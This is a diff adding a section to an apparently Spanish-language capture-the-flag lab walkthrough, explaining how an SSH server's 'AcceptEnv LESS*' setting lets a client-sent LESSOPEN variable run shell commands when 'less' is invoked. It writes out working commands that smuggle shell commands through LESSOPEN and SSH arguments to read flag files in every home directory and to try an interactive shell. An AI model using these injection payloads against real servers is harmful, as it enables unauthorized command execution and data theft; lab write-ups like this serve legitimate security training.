@@ -65,3 +65,39 @@ ssh -p 2331 -i eve_ecdsa eve@10.168.192.7 "date; cat ~/*flag* 2>/dev/null"
 
 > Si `date; ...` no cuela, probar otros separadores de shell en el mismo lugar: `date && ...`,
 > `date | ...`, o con substitución de comando tipo `` date `cat ~/flag` ``/`date $(cat ~/flag)`.
+
+---
+
+## 3. You Accept Too Much
+
+📍 **Kali, en `~/Descargas`** (necesitás la clave `bob_ecdsa` que da seclab para este ejercicio).
+
+El server tiene `AcceptEnv LESS*` en su `sshd_config`: eso le dice a sshd que acepte del cliente
+cualquier variable de entorno que empiece con `LESS` (`LESSOPEN`, `LESSCLOSE`, `LESSPIPE`) y la
+meta en el entorno de la sesión de login. El problema es que `LESSOPEN`/`LESSCLOSE` **son
+comandos** — `less` los ejecuta como preprocesador/postprocesador de cualquier archivo que abra.
+Si en algún momento de la sesión de bob (manual o automático, por ejemplo un script de bienvenida
+que hace `less motd.txt`) se invoca `less`, lo que pusiste en `LESSOPEN` corre como shell.
+
+Por default `ssh` NO manda esas variables aunque el server las acepte — hay que pedírselo
+explícitamente con `SendEnv`:
+
+```bash
+chmod 0600 bob_ecdsa
+export LESSOPEN='|/bin/sh -c "id; cat ~/*flag* 2>/dev/null; cat /home/*/*flag* 2>/dev/null" #%s'
+export LESSCLOSE='/bin/true'
+ssh -p 2331 -i bob_ecdsa -o SendEnv="LESSOPEN LESSCLOSE LESSPIPE" bob@10.168.192.7
+```
+
+Si al conectar no pasa nada solo (es decir, nadie invoca `less` automáticamente al loguear),
+disparalo vos mismo contra cualquier archivo ya en esa misma sesión:
+
+```bash
+less /etc/hostname
+# el flag (o lo que haya hecho el payload) va a aparecer en la salida de less o antes de que abra
+```
+
+> El payload de `LESSOPEN` de arriba solo lee flags conocidos; si no aparece nada, cambiarlo por
+> algo más agresivo tipo `'|/bin/sh -c "bash -i >&2" #%s'` para intentar una shell interactiva, o
+> `'|/bin/sh -c "id > /tmp/poc; cat /tmp/poc" #%s'` para confirmar primero que el comando corre
+> antes de ir por el flag.
